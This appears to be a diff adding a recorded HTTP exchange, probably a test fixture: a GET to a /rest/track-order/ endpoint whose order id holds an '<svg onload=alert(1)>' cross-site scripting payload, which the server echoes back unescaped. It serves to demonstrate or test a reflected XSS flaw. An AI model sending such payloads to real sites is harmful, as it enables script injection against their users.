@@ -1,0 +1,13 @@
+{
+ "method": "GET",
+ "path": "/rest/track-order/PH5W1%3Csvg%20onload%3Dalert%281%29%3E",
+ "status": 200,
+ "body": {
+  "status": "success",
+  "data": [
+   {
+    "orderId": "PH5W1<svg onload=alert(1)>"
+   }
+  ]
+ }
+}
